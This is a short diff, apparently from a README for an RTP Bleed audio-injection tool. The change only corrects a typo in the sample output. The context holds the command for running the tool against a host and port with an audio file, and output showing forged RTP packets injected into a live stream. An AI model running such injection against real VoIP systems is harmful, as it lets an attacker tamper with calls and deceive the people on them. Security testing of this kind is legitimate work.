@@ -48,7 +48,7 @@ $ python3 rtpbleedinject.py -i 192.168.1.1 -p 10070 -f audio.wav
 [-] Current Seq: 1457
 [-] Current Timestamp: e11cb785
 [-] SSRC: 0ba5415a
-[-] Verssion: 8000
+[-] Version: 8000
 [+] Injecting RTP audio ...
 [+] Sending packet 218416 of 477344 (version: 8000, seq: 1704, timestamp: e11e63a5, ssrc: 0ba5415a)
 ```
